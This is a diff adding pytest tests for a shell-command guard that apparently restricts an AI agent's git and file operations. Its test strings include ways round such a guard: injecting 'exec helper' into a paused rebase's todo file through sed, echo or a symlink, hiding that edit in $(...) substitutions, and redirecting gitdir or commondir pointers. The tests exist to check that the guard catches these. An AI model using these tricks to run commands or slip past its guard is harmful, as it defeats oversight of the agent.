+    edit = "sed -i '1i exec helper' .git/rebase-merge/git-rebase-todo"
+    assert tree.check(edit) is None
+    assert tree.check(f"{edit}; git rebase --continue") is not None
+    assert tree.check(f'X="$({edit})" git rebase --continue') is not None
+    assert tree.check(f"PROBE=${{UNSET:-$({edit})}} git rebase --continue") is not None
+
+
+@pytest.mark.parametrize("flag", ["-i", "--in-place", "-i -e", "--in-place --expression"])
+def test_sed_records_each_write(tree: Tree, flag: str) -> None:
+    checker = rmguard.Checker(tree.home, str(tree.root), tree.home)
+    assert checker.scan(f"sed {flag} 's/a/b/' first second") is None
+    assert checker.created == {str(tree.root / name) for name in ("first", "second")}
+
+
+@pytest.mark.parametrize("strategy", ["helper", "ort\nhelper", "", " ort", "ort "])
+def test_rebase_saved_strategy(tree: Tree, paused: Path, strategy: str) -> None:
+    path = paused / "strategy"
+    path.write_text("ort\n")
+    assert tree.check("git rebase --continue") is None
+    path.write_text(strategy + "\n")
+    assert tree.check("git rebase --continue") is not None
+
+
+@pytest.fixture
+def linked(tree: Tree) -> Path:
+    common = Path(tree.home) / "src" / "project" / ".git"
+    common.parent.mkdir(parents=True)
+    marker = tree.root / ".git"
+    marker.rename(common)
+    admin = common / "worktrees" / tree.root.name
+    admin.mkdir(parents=True)
+    (admin / "commondir").write_text("../..\n")
+    (admin / "gitdir").write_text(f"{marker}\n")
+    marker.write_text(f"gitdir: {admin}\n")
+    return admin
+
+
+@pytest.mark.parametrize("command", AGENT_ROOT_GIT_ALLOWED)
+def test_registered_worktree(tree: Tree, linked: Path, command: str) -> None:
+    assert tree.check(command) is None
+
+
+@pytest.mark.parametrize("pointer", [".git", "commondir", "gitdir"])
+def test_unrelated_worktree_pointer(tree: Tree, linked: Path, pointer: str) -> None:
+    other = Path(tree.home) / "other" / ".git"
+    other.mkdir(parents=True)
+    if pointer == ".git":
+        (tree.root / pointer).write_text(f"gitdir: {other}\n")
+    else:
+        (linked / pointer).write_text(f"{other}\n")
+    assert tree.check("git reset --hard") is not None
+
+
+def test_standalone_repo_cannot_redirect_common_dir(tree: Tree) -> None:
+    (tree.root / ".git" / "commondir").write_text(f"{tree.home}/outside\n")
+    assert tree.check("git merge main") is not None
+
+
+def test_rebase_after_write_through_alias(tree: Tree, paused: Path) -> None:
+    alias = tree.root / "todo"
+    alias.symlink_to(paused / "git-rebase-todo")
+    assert tree.check("echo 'exec helper' >> todo && git rebase --continue") is not None
+
+
+def test_linked_worktree_rebase_write(tree: Tree, linked: Path) -> None:
+    state = linked / "rebase-merge"
+    state.mkdir()
+    (state / "end").write_text("1\n")
+    todo = state / "git-rebase-todo"
+    todo.write_text("pick abc1234 msg\n")
+    assert tree.check("git rebase --continue") is None
+    assert tree.check(f"echo 'exec helper' > {todo} && git rebase --continue") is not None
+
+
+@pytest.mark.parametrize("name", ["gitdir", "commondir"])
+def test_linked_worktree_requires_regular_pointers(tree: Tree, linked: Path, name: str) -> None:
+    pointer = linked / name
+    saved = pointer.rename(linked / "saved")
+    assert tree.check("git merge main") is not None
+    pointer.symlink_to(saved)
+    assert tree.check("git merge main") is not None
+
+
+def test_pending_gitfile_replacement(tree: Tree, linked: Path) -> None:
+    assert tree.check("echo 'gitdir: ../other' > .git && git reset --hard") is not None
